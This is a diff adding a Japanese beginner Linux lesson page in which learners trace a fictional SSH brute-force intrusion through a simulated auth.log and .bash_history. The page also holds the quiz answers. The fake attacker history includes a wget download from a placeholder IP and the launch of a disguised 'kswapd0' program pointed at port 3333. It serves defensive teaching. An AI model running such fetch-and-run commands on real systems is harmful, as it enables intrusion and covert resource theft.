@@ -1,0 +1,388 @@
+<!doctype html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>レッスン8 総仕上げ:あやしいログインを探せ</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=M+PLUS+Rounded+1c:wght@500;800&family=Zen+Maru+Gothic:wght@500;700&family=M+PLUS+1+Code:wght@500;700&display=swap">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<div class="layout">
+<nav class="toc" id="toc" aria-label="もくじ"></nav>
+<main class="wrap">
+
+<header class="hero">
+  <span class="eyebrow">はじめてのLinuxコマンド</span>
+  <h1>レッスン8 総仕上げ:あやしいログインを探せ</h1>
+  <p class="sub">これまでのコマンドを組み合わせて、侵入の足あとをたどる</p>
+  <div class="meta"><span class="chip">所要時間 約15分</span><span class="chip">使うコマンド これまでの全部</span><span class="chip">スタンプ 1つ</span><span class="chip" id="clearChip" hidden>クリア済み</span></div>
+  <p class="caution" id="noAgree" hidden><b>まだ約束にチェックしていません。</b><a href="index.html">コースの紹介</a>で「はじめる前の約束」を読んでから進めてください。</p>
+</header>
+
+<section class="scene" aria-labelledby="s1">
+  <div class="scene-head"><span class="scene-no">①</span><h2 id="s1">test は、どうやって入った？</h2></div>
+  <div class="msg pt-lee"><span class="avatar"><svg aria-hidden="true"><use href="#av-lee"/></svg></span><p class="bubble"><span class="name">リー先輩</span>あやしいプロセスを動かしていたのは、もう使っていないはずの <code>test</code> アカウントだった。サーバーへのログインは、ぜんぶ <code>/var/log/auth.log</code> に記録されている。ここから、何があったのかを順番にたどろう。</p></div>
+  <div class="msg pt-mamoru right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamoru"/></svg></span><p class="bubble"><span class="name">マモル君</span>今日は、どのコマンドを使えばいいか、教えてもらえないんですか？</p></div>
+  <div class="msg pt-lee"><span class="avatar"><svg aria-hidden="true"><use href="#av-lee"/></svg></span><p class="bubble"><span class="name">リー先輩</span>総仕上げだからね。何を調べるかだけ伝えるから、コマンドは自分で考えてみて。困ったら、ヒントのボタンがあるよ。</p></div>
+  <p>サーバーへのログインは、SSH(エスエスエイチ)というしくみで行います。auth.log の1行は、たとえばこんな形です。</p>
+  <div class="pt-term pt-term-static" aria-label="auth.log の例">
+    <div class="term-out"><div>12/05 09:58:12 kagimaru sshd[3120]: Accepted publickey for lee from 192.0.2.44 port 51022 ssh2</div><div>12/03 04:21:07 kagimaru sshd[1842]: Failed password for invalid user admin from 198.51.100.61 port 40022 ssh2</div></div>
+  </div>
+  <div class="tablewrap">
+    <table class="vs">
+      <thead><tr><th scope="col">言葉</th><th scope="col">意味</th></tr></thead>
+      <tbody>
+        <tr><th scope="row"><code>Accepted</code></th><td>ログイン<strong>成功</strong>(publickey は鍵で、password はパスワードで)</td></tr>
+        <tr><th scope="row"><code>Failed password</code></th><td>パスワードがちがって、ログイン<strong>失敗</strong></td></tr>
+        <tr><th scope="row"><code>invalid user</code></th><td>そもそも存在しない名前でログインしようとした</td></tr>
+        <tr><th scope="row"><code>for 名前 from IPアドレス</code></th><td>どのアカウントに、どこからログインしようとしたか</td></tr>
+      </tbody>
+    </table>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s2">
+  <div class="scene-head"><span class="scene-no">②</span><h2 id="s2">ミッション1:ログインに成功したのはだれ？</h2></div>
+  <div class="lab">
+    <div class="lab-head"><h3>練習用サーバー</h3><span>本物のサーバーには接続しません</span></div>
+    <p class="lab-intro">auth.log から、<strong>ログインに成功した行だけ</strong>を取り出して、test の行を探そう。</p>
+    <div id="t1"></div>
+    <ul class="pt-tasks" id="t1Tasks"></ul>
+    <p class="res" id="t1Res" aria-live="polite" hidden></p>
+  </div>
+  <div class="lab">
+    <div class="lab-head"><h3>クイズ:いつ、どこから？</h3><span>まちがえた選択肢は消えていきます</span></div>
+    <p class="lab-intro">test がログインに成功したのは、いつ、どこから？</p>
+    <div class="opts mono" id="q1"></div>
+    <p class="res" id="q1Res" aria-live="polite" hidden></p>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s3">
+  <div class="scene-head"><span class="scene-no">③</span><h2 id="s3">ミッション2:その前に、何回ためした？</h2></div>
+  <div class="msg pt-mamoru right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamoru"/></svg></span><p class="bubble"><span class="name">マモル君</span>203.0.113.200 って、レッスン5のランキングで1位だったIPアドレスです！</p></div>
+  <div class="msg pt-lee"><span class="avatar"><svg aria-hidden="true"><use href="#av-lee"/></svg></span><p class="bubble"><span class="name">リー先輩</span>Webサイトのログイン画面でうまくいかなかったあと、SSHのほうをねらったのかもしれないね。成功するまでに、何回失敗していたか数えてみよう。</p></div>
+  <div class="lab">
+    <div class="lab-head"><h3>練習用サーバー</h3><span>本物のサーバーには接続しません</span></div>
+    <p class="lab-intro">auth.log の中で、<code>Failed password for test</code> と書かれた行が何行あるか数えよう。空白を含む文字を探すときは、<code>"</code> でかこみます。</p>
+    <div id="t2"></div>
+    <ul class="pt-tasks" id="t2Tasks"></ul>
+    <p class="res" id="t2Res" aria-live="polite" hidden></p>
+  </div>
+  <div class="lab">
+    <div class="lab-head"><h3>クイズ:何回？</h3><span>まちがえた選択肢は消えていきます</span></div>
+    <p class="lab-intro">test のパスワードは、何回まちがえられていた？</p>
+    <div class="opts mono" id="q2"></div>
+    <p class="res" id="q2Res" aria-live="polite" hidden></p>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s4">
+  <div class="scene-head"><span class="scene-no">④</span><h2 id="s4">ミッション3:入ったあと、何をした？</h2></div>
+  <div class="msg pt-lee"><span class="avatar"><svg aria-hidden="true"><use href="#av-lee"/></svg></span><p class="bubble"><span class="name">リー先輩</span>Linuxでは、打ったコマンドが、自分の部屋の <code>.bash_history</code> というかくしファイルに残ることが多い。test の部屋は test 本人しか入れないけど、調査のために、管理者の力を借りよう。</p></div>
+  <div class="lab">
+    <div class="lab-head"><h3>練習用サーバー</h3><span>本物のサーバーには接続しません</span></div>
+    <p class="lab-intro">3つ調べよう。</p>
+    <ol>
+      <li>auth.log の、test が出てくる行の<strong>最後のほう</strong>を見て、ログインのあとに何をしようとしたか確かめる</li>
+      <li>test の部屋 <code>/home/test</code> の中を、<strong>かくしファイルもふくめて</strong>見る</li>
+      <li>見つけた <code>.bash_history</code> を読む</li>
+    </ol>
+    <div id="t3"></div>
+    <ul class="pt-tasks" id="t3Tasks"></ul>
+    <p class="res" id="t3Res" aria-live="polite" hidden></p>
+  </div>
+  <div class="lab">
+    <div class="lab-head"><h3>クイズ:攻撃者がしたこと</h3><span>まちがえた選択肢は消えていきます</span></div>
+    <p class="lab-intro">.bash_history と auth.log からわかる、攻撃者がしたことは？</p>
+    <div class="opts" id="q3"></div>
+    <p class="res" id="q3Res" aria-live="polite" hidden></p>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s5">
+  <div class="scene-head"><span class="scene-no">⑤</span><h2 id="s5">ミッション4:できごとを時間の順に並べる</h2></div>
+  <p>調べたことを、報告のために時間の順に整理します。それぞれのできごとに、1〜5の番号を付けよう。</p>
+  <div class="lab">
+    <div class="lab-head"><h3>タイムラインを作ろう</h3><span>答え合わせで解説が出ます</span></div>
+    <div class="accts" id="q4"></div>
+    <div class="btns"><button class="btn" type="button" id="q4Check">答え合わせ</button></div>
+    <p class="res" id="q4Res" aria-live="polite" hidden></p>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s6">
+  <div class="scene-head"><span class="scene-no">⑥</span><h2 id="s6">事件のまとめと、これからの対策</h2></div>
+  <div class="msg pt-mamoru right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamoru"/></svg></span><p class="bubble"><span class="name">マモル君</span>使っていないアカウントの、弱いパスワードが入口になっていたんですね。</p></div>
+  <div class="msg pt-lee"><span class="avatar"><svg aria-hidden="true"><use href="#av-lee"/></svg></span><p class="bubble"><span class="name">リー先輩</span>そう。それに、sudo を使える人をしぼっていたから、root までは取られずにすんだ。記録が残っていたから、ここまでたどれたんだ。マモル君、よくがんばったね。</p></div>
+  <div class="todo">
+    <h3>リー先輩の対策リスト</h3>
+    <ul>
+      <li><b>証拠を保管してから止める</b>:ここまでの記録と /tmp/.cache の中身を保管したうえで、あやしいプロセスを止めて、プログラムを片づける</li>
+      <li><b>使っていないアカウントを消す</b>:test アカウントを止める。ほかにも、使っていないアカウントが残っていないか、定期的に見直す</li>
+      <li><b>パスワードでのログインをやめる</b>:SSHは、推測されるおそれのあるパスワードではなく、鍵(publickey)でだけログインできるようにする</li>
+      <li><b>くり返し失敗する相手を止める</b>:203.0.113.200 からの通信を止める。失敗が続いた相手を自動で止めるしくみも入れる</li>
+      <li><b>見張りを続ける</b>:レッスン5のランキングを毎朝自動で作り、いつもとちがう数になったら知らせる</li>
+    </ul>
+  </div>
+  <div class="tablewrap">
+    <table class="vs">
+      <thead><tr><th scope="col">この事件で使ったこと</th><th scope="col">習ったレッスン</th></tr></thead>
+      <tbody>
+        <tr><th scope="row">夜中のあやしいアクセスに気づく(<code>tail -f</code>、<code>less</code>)</th><td>レッスン2</td></tr>
+        <tr><th scope="row">証拠をコピーして作業場所を作る(<code>mkdir</code>、<code>cp</code>)</th><td>レッスン3</td></tr>
+        <tr><th scope="row">記録から手がかりを探す(<code>grep</code>)</th><td>レッスン4</td></tr>
+        <tr><th scope="row">失敗の多い相手をランキングにする(パイプ)</th><td>レッスン5</td></tr>
+        <tr><th scope="row">管理者の力で調べる、片づける(<code>sudo</code>)</th><td>レッスン6</td></tr>
+        <tr><th scope="row">あやしいプロセスと通信を見つける(<code>top</code>、<code>ps</code>、<code>ss</code>)</th><td>レッスン7</td></tr>
+      </tbody>
+    </table>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s7">
+  <div class="scene-head"><span class="scene-no">⑦</span><h2 id="s7">コースのおわりに</h2></div>
+  <div class="pt-flag pt-stamp" id="flag" hidden>
+    <span class="pt-flag-label">スタンプ獲得</span>
+    <b class="pt-stamp-mark">レッスン8 クリア！</b>
+    <span class="note" id="allNote">事件の足あとを、最後までたどれたね。スタンプは、このブラウザに保存されました。</span>
+  </div>
+  <div class="pt-progress" id="flagNote">
+    <p class="note">次をすべて終えると、スタンプを獲得できます。</p>
+    <ul id="progress"></ul>
+  </div>
+  <div class="msg pt-lee"><span class="avatar"><svg aria-hidden="true"><use href="#av-lee"/></svg></span><p class="bubble"><span class="name">リー先輩</span>最初は黒い画面をこわがっていたマモル君が、いまでは記録から侵入の足あとをたどれるようになった。ここまでのコマンドがあれば、サーバーの調べものの多くはこなせるよ。本物のサーバーでは、コースの最初の約束を忘れずにね。</p></div>
+  <div class="msg pt-mamoru right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamoru"/></svg></span><p class="bubble"><span class="name">マモル君</span>はい！ 意味のわからないコマンドは打たない、許可をもらってから試す、ですね。ありがとうございました！</p></div>
+  <a class="start" id="next" role="link" aria-disabled="true">修了証へ進む</a>
+</section>
+
+<nav class="pager" id="pager" aria-label="ページ移動"></nav>
+<footer>まもリスとカギまるのセキュリティ教室</footer>
+</main>
+</div>
+<script src="../assets/site.js"></script>
+<script src="../assets/term.js"></script>
+<script>
+/* ---------- lesson 8: follow the intruder through auth.log and .bash_history with everything learned → stamp (saved in this browser only) ---------- */
+(function(){
+  var STAMP_KEY = "linux-stamps-v1", LESSON = 8, HOME = "/home/mamoru", AUTH_PATH = "/var/log/auth.log", BAD = "203.0.113.200";
+  function $(id){ return document.getElementById(id); }
+  function el(tag, cls, text){ var e = document.createElement(tag); if (cls) e.className = cls; if (text != null) e.textContent = text; return e; }
+  function readStamps(){ try { return JSON.parse(localStorage.getItem(STAMP_KEY) || "[]"); } catch(e){ return []; } }
+  function saveStamp(){ var s = readStamps(); if (s.indexOf(LESSON) === -1){ s.push(LESSON); try { localStorage.setItem(STAMP_KEY, JSON.stringify(s)); } catch(e){} } }
+  function result(box, kind, head, text){
+    box.hidden = false; box.className = "res " + kind; box.textContent = "";
+    box.appendChild(el("b", null, head)); box.appendChild(document.createTextNode(text));
+  }
+  try { if (localStorage.getItem("linux-agree-v1") !== "1") $("noAgree").hidden = false; } catch(e){}
+
+  var pages = [];
+  TOC.forEach(function(c){ if (c.ch.indexOf("Linuxコマンド") !== -1) pages = c.pages; });
+  var next = $("next");
+  if (pages[9] && pages[9].href){ next.href = "../" + pages[9].href; next.removeAttribute("aria-disabled"); }
+  else next.textContent = "修了証(準備中)";
+
+  var done = {t1:false, q1:false, t2:false, q2:false, t3:false, q3:false, q4:false};
+  var STEPS = {t1:"ミッション1:ログインに成功した行を取り出す", q1:"クイズ:test がいつ、どこからログインしたか答える", t2:"ミッション2:test のパスワードの失敗を数える",
+               q2:"クイズ:失敗の回数を答える", t3:"ミッション3:auth.log と .bash_history で、入ったあとのことを調べる", q3:"クイズ:攻撃者がしたことを答える", q4:"ミッション4:タイムラインを正しく並べる"};
+  function renderProgress(){
+    var ul = $("progress"); ul.textContent = "";
+    Object.keys(STEPS).forEach(function(k){ ul.appendChild(el("li", done[k] ? "done" : "", STEPS[k])); });
+  }
+  function showStamp(){
+    $("flag").hidden = false; $("flagNote").hidden = true; $("clearChip").hidden = false;
+    var s = readStamps(), all = [1,2,3,4,5,6,7,8].every(function(n){ return s.indexOf(n) !== -1; });
+    if (all) $("allNote").textContent = "これで全8レッスンのスタンプがそろいました。コース修了、おめでとう！";
+  }
+  function finish(key){
+    if (done[key]) return;
+    done[key] = true; renderProgress();
+    for (var k in done) if (!done[k]) return;
+    saveStamp(); showStamp();
+    if (window.Site) Site.markDone();
+  }
+  renderProgress();
+  if (readStamps().indexOf(LESSON) !== -1) showStamp();
+
+  function tasks(id, defs, onAll){
+    var ul = $(id), items = {}, left = defs.length;
+    defs.forEach(function(d){ var li = el("li", null, d[1]); items[d[0]] = li; ul.appendChild(li); });
+    return function(key){
+      var li = items[key];
+      if (!li || li.className === "done") return false;
+      li.className = "done"; left--;
+      if (!left) onAll();
+      return true;
+    };
+  }
+
+  /* ---- auth.log for 12/01–12/05: the same every time (a fixed seed) ---- */
+  var TEST_FAILS = 57;
+  function authLog(){
+    var seed = 20261205;
+    function rnd(){ seed = (seed * 1103515245 + 12345) % 2147483648; return seed / 2147483648; }
+    function hms(t){ function p(n){ return (n < 10 ? "0" : "") + n; } return p(Math.floor(t / 3600) % 24) + ":" + p(Math.floor(t / 60) % 60) + ":" + p(t % 60); }
+    var ev = [], pid = 1800;
+    function add(day, t, msg){ ev.push({day: day, t: t, s: "kagimaru sshd[" + (pid++) + "]: " + msg}); }
+    for (var d = 1; d <= 5; d++){
+      add(d, 9 * 3600 + 58 * 60 + Math.floor(rnd() * 60), "Accepted publickey for lee from 192.0.2.44 port " + (50000 + Math.floor(rnd() * 9999)) + " ssh2");
+      if (d >= 2) add(d, 10 * 3600 + 10 * 60 + Math.floor(rnd() * 60), "Accepted password for mamoru from 192.0.2.81 port " + (50000 + Math.floor(rnd() * 9999)) + " ssh2");
+    }
+    /* background noise: robots trying common names all over the internet */
+    var BOTS = ["198.51.100.61", "198.51.100.140", "203.0.113.17", "192.0.2.201", "198.51.100.9"], NAMES = ["admin", "root", "oracle", "ubuntu", "pi", "user", "guest"];
+    for (var i = 0; i < 380; i++){
+      var who = NAMES[Math.floor(rnd() * NAMES.length)], ip = BOTS[Math.floor(rnd() * BOTS.length)], day = 1 + Math.floor(rnd() * 5), t = Math.floor(rnd() * 86000);
+      add(day, t, who === "root" ? "Failed password for root from " + ip + " port " + (30000 + Math.floor(rnd() * 30000)) + " ssh2"
+                                 : "Failed password for invalid user " + who + " from " + ip + " port " + (30000 + Math.floor(rnd() * 30000)) + " ssh2");
+    }
+    /* the intrusion on 12/04 */
+    var T0 = 3 * 3600 + 5 * 60;
+    for (var k = 0; k < TEST_FAILS; k++) add(4, T0 + k * 7, "Failed password for test from " + BAD + " port " + (40000 + k) + " ssh2");
+    add(4, 3 * 3600 + 12 * 60 + 44, "Accepted password for test from " + BAD + " port 40112 ssh2");
+    ev.push({day: 4, t: 3 * 3600 + 14 * 60 + 2, s: "kagimaru sudo: test : user NOT in sudoers ; TTY=pts/1 ; PWD=/tmp/.cache ; USER=root ; COMMAND=/bin/bash"});
+    add(4, 3 * 3600 + 15 * 60 + 30, "Disconnected from user test " + BAD + " port 40112");
+    ev.push({day: 5, t: 10 * 3600 + 2 * 60 + 40, s: "kagimaru sudo: lee : USER=root ; COMMAND=systemctl reload nginx"});
+    ev.sort(function(x, y){ return x.day - y.day || x.t - y.t; });
+    return ev.map(function(e){ return "12/0" + e.day + " " + hms(e.t) + " " + e.s; });
+  }
+  var AUTH = authLog();
+  var HISTORY = ["cd /tmp", "mkdir .cache", "cd .cache", "wget http://198.51.100.200/k.tar.gz", "tar xzf k.tar.gz", "rm k.tar.gz",
+                 "chmod +x kswapd0", "./kswapd0 -o 198.51.100.200:3333 --quiet &", "sudo -i", "exit"].join("\n");
+
+  var D = MockShell.dir, F = MockShell.file;
+  function server(){
+    return D({
+      home: D({
+        mamoru: D({ "memo.txt": F("マモル君へ\n総仕上げだ。auth.log から、test の足あとをたどろう。  ― リー"), case1203: D({ "notes.txt": F("(調査メモ)", {mode: "600"}) }) }),
+        lee: D({}, {deny: true, mode: "700", owner: "lee", group: "lee"}),
+        test: D({ ".bash_history": F(HISTORY, {mode: "600", owner: "test", group: "test"}), ".profile": F("(初期設定)", {owner: "test", group: "test"}) }, {deny: true, mode: "700", owner: "test", group: "test"})
+      }),
+      etc: D({ hostname: F("kagimaru") }),
+      tmp: D({ ".cache": D({ kswapd0: F("(プログラムなので、文字としては読めません)", {mode: "755", owner: "test", group: "test"}) }, {mode: "755", owner: "test", group: "test"}) }),
+      var: D({ log: D({ "auth.log": F(AUTH.join("\n"), {mode: "640", group: "adm"}), nginx: D({ "access.log": F("(このレッスンでは使いません)") }) }) })
+    });
+  }
+  var HELP = ["使えるコマンド(これまでの全部):", "  pwd / ls(-a -l) / cd               場所の確認と移動", "  cat / head / tail / less           ファイルを読む", "  mkdir / touch / cp / mv / rm       作る・動かす・消す",
+              "  find / grep(-i -c -n -v -r)        探す", "  A | B、wc -l、sort、uniq -c、cut    つなげる・数える・並べる", "  ls -l / chmod / sudo               権限", "  top / ps aux / ss                  動いているもの", "  clear                              画面を消す"];
+  var WELCOME = ["練習用サーバーです。本物のサーバーには接続しません。", "「help」で使えるコマンドを表示します。"];
+  function shell(id, extra){
+    var c = {user: "mamoru", host: "kagimaru", home: HOME, groups: ["mamoru", "adm"], sudoLog: AUTH_PATH, help: HELP, welcome: WELCOME, fs: server(),
+             procs: [{user: "test", pid: 4242, cpu: 97.8, mem: 12.5, start: "Dec04", cmd: "/tmp/.cache/kswapd0 -o 198.51.100.200:3333 --quiet"}, {user: "mamoru", pid: 5301, cpu: 0.0, mem: 0.1, start: "10:10", cmd: "-bash"}]};
+    for (var k in extra) c[k] = extra[k];
+    return MockShell(id, c);
+  }
+  function outText(i){ return (i.output || []).join("\n"); }
+  function greps(i){ return (i.stages || []).filter(function(s){ return s.name === "grep"; }); }
+
+  function single(key, options, answer, explain, wrong){
+    var box = $(key), res = $(key + "Res"), buttons = [];
+    options.forEach(function(o, i){
+      var b = el("button", "opt" + (box.classList.contains("mono") ? " mono" : ""), o); b.type = "button";
+      b.addEventListener("click", function(){
+        if (i === answer){
+          buttons.forEach(function(x){ x.disabled = true; });
+          b.classList.add("is-ok"); result(res, "ok", "正解！ ", explain);
+          finish(key);
+        } else {
+          b.disabled = true; b.classList.add("is-ng");
+          result(res, "ng", "ちがうみたい。 ", wrong[i] || "もう一度考えてみよう。");
+        }
+      });
+      buttons.push(b); box.appendChild(b);
+    });
+  }
+
+  /* --- mission 1: successful logins --- */
+  var t1 = tasks("t1Tasks", [["acc", "grep で、ログインに成功した行(Accepted)を取り出す"]], function(){
+    finish("t1"); result($("t1Res"), "ok", "見つけた！ ", "lee(鍵)と mamoru(パスワード)は毎日のログイン。そのなかに、test のパスワードでのログインが1行だけまぎれていました。");
+  });
+  shell("t1", {hint: "成功した行には Accepted と書いてある。grep で探そう。", answer: "grep Accepted /var/log/auth.log",
+    after: function(i){ if (greps(i).some(function(s){ return /accepted/i.test(s.operands[0] || ""); }) && outText(i).indexOf("Accepted password for test") !== -1) t1("acc"); }});
+  single("q1", ["A. 12/04 03:12 に 203.0.113.200 から", "B. 12/05 10:10 に 192.0.2.81 から", "C. 12/01 09:58 に 192.0.2.44 から"], 0,
+    "12/04 の夜中3時12分、203.0.113.200 から、test のパスワードでログインに成功していました。あやしいプロセスが動きはじめた日(Dec04)とも合います。",
+    {1:"それは、マモル君自身のログインです。", 2:"それは、リー先輩の鍵でのログインです。"});
+
+  /* --- mission 2: count the failures --- */
+  var t2 = tasks("t2Tasks", [["count", "Failed password for test の行を数える"]], function(){
+    finish("t2"); result($("t2Res"), "ok", "数えられた！ ", TEST_FAILS + "回。7秒おきに、パスワードを次々とためしていました。人間の手ではなく、道具を使った総当たりです。");
+  });
+  shell("t2", {hint: "grep で \"Failed password for test\" を探して、wc -l につなぐ(または grep -c)。", answer: "grep \"Failed password for test\" /var/log/auth.log | wc -l",
+    after: function(i){
+      var last = (i.output || []).slice(-1)[0];
+      var gs = greps(i), all = gs.map(function(s){ return s.operands[0] || ""; }).join(" ");
+      if (String(last).trim() === String(TEST_FAILS) && /fail/i.test(all) && /test/.test(all)) t2("count");
+      else if (gs.length && /test/.test(all) && !/fail/i.test(all) && !done.t2) result($("t2Res"), "info", "おしい:", "test が出てくる行には、成功や sudo の行もまざっています。「Failed password for test」で探そう。");
+    }});
+  single("q2", ["12", String(TEST_FAILS), "380"], 1,
+    TEST_FAILS + "回まちがえたあと、58回目で当たりました。test のパスワードは、推測されやすい弱いものだったのです。",
+    {0:"もう一度、数えた結果を見てみよう。", 2:"380は、世界中のロボットが、いろいろな名前でためしてきた失敗の数に近い数です。test への失敗だけを数えよう。"});
+
+  /* --- mission 3: after the login --- */
+  var t3 = tasks("t3Tasks", [["sudo", "auth.log で、test がログインのあとにしようとしたことを見る"], ["ls", "/home/test を、かくしファイルもふくめて見る"], ["hist", ".bash_history を読む"]], function(){
+    finish("t3"); result($("t3Res"), "ok", "足あとがつながった！ ", "/tmp にかくしディレクトリを作り、外からプログラムを取ってきて動かし、root になろうとして失敗していました。");
+  });
+  shell("t3", {hint: "1. grep test でしぼって tail。 2. ls -a に sudo を付ける。 3. cat に sudo を付ける。", answer: "grep test /var/log/auth.log | tail -n 3",
+    after: function(i){
+      var o = outText(i);
+      if (o.indexOf("NOT in sudoers") !== -1){ if (t3("sudo") && !done.t3) result($("t3Res"), "info", "1つ目:", "test は sudo で root になろうとして、「sudo を使える人の名簿にない」と断られていました。次は /home/test の中を見よう。"); }
+      if (i.name === "ls" && o.indexOf(".bash_history") !== -1){ if (t3("ls") && !done.t3) result($("t3Res"), "info", "2つ目:", ".bash_history が見つかりました。sudo を付けて読んでみよう。"); }
+      if (o.indexOf("chmod +x kswapd0") !== -1) t3("hist");
+      if (/^(ls|cat|less|head|tail)$/.test(i.name) && !i.sudo && (i.operands || []).some(function(x){ return /\/home\/test/.test(x); }) && !done.t3) result($("t3Res"), "info", "断られた？ ", "/home/test は test 本人しか入れません。前に sudo を付けよう。");
+    }});
+  /* refusals never reach "after", so watch the terminal output for them */
+  (function(){
+    var box = $("t3"), told = false;
+    new MutationObserver(function(){
+      if (told || done.t3) return;
+      if (/\/home\/test[^\n]*Permission denied/.test(box.querySelector(".term-out").textContent)){ told = true; result($("t3Res"), "info", "断られた:", "/home/test は test 本人しか入れません。前に sudo を付けて、管理者の力を借りよう。"); }
+    }).observe(box, {childList: true, subtree: true});
+  })();
+  single("q3", ["A. /tmp にかくしディレクトリを作って、外から取ってきたプログラムを動かした", "B. Webサイトのページを書きかえた", "C. ほかの人のパスワードを変えた"], 0,
+    "mkdir .cache でかくしディレクトリを作り、wget で外からプログラムを取ってきて、chmod +x で動かせるようにして、./kswapd0 で動かしていました。レッスン3や6で習ったコマンドが、攻撃にも使われていたのです。",
+    {1:".bash_history に、Webサイトのファイルをさわったあとはありませんでした。", 2:"sudo で root になろうとしましたが、断られています。ほかの人のパスワードは変えられません。"});
+
+  /* --- mission 4: timeline --- */
+  var EVENTS = [
+    {t:"SSHで、test のパスワードを57回ためす", a:2},
+    {t:"/tmp/.cache にプログラムを置いて動かす", a:4},
+    {t:"Webサイトのログイン画面で、失敗をくり返す(12/02)", a:1},
+    {t:"sudo で root になろうとして、断られる", a:5},
+    {t:"test のパスワードで、ログインに成功する", a:3}
+  ];
+  var q4 = $("q4"), picks = [], marks = [];
+  EVENTS.forEach(function(s, i){
+    var row = el("div", "acct");
+    row.appendChild(el("span", "nm", s.t));
+    var seg = el("div", "seg ctl"); seg.setAttribute("role", "group"); seg.setAttribute("aria-label", s.t + " の順番");
+    var mark = el("span", "st"); mark.hidden = true; marks.push(mark);
+    [1,2,3,4,5].forEach(function(n){
+      var b = el("button", null, String(n)); b.type = "button"; b.setAttribute("aria-pressed", "false");
+      b.addEventListener("click", function(){ picks[i] = n; Array.prototype.forEach.call(seg.children, function(x){ x.setAttribute("aria-pressed", x === b ? "true" : "false"); }); });
+      seg.appendChild(b);
+    });
+    row.appendChild(seg); row.appendChild(mark); q4.appendChild(row);
+  });
+  $("q4Check").addEventListener("click", function(){
+    var empty = EVENTS.filter(function(s, i){ return picks[i] == null; }).length;
+    if (empty){ result($("q4Res"), "info", "", "まだ番号を選んでいないできごとが " + empty + " つあります。"); return; }
+    var right = 0;
+    EVENTS.forEach(function(s, i){
+      var ok = picks[i] === s.a; if (ok) right++;
+      marks[i].hidden = false; marks[i].className = "st " + (ok ? "safe" : "reset");
+      marks[i].textContent = ok ? "○" : "×";
+    });
+    if (right === EVENTS.length){
+      Array.prototype.forEach.call(q4.querySelectorAll(".seg button"), function(b){ b.disabled = true; });
+      this.disabled = true;
+      result($("q4Res"), "ok", "タイムライン完成！ ", "12/02 Webサイトでの失敗 → 12/04 03:05 SSHで総当たり → 03:12 ログイン成功 → プログラムを動かす → 03:14 sudo に失敗。.bash_history の順番と、auth.log の時刻を合わせると、この順番がわかります。");
+      finish("q4");
+    } else result($("q4Res"), "info", EVENTS.length + "つ中 " + right + "つ 正解。 ", "番号を選びなおして、もう一度答え合わせしてみよう。auth.log の時刻と、.bash_history の順番がヒントです。");
+  });
+})();
+</script>
+</body>
+</html>
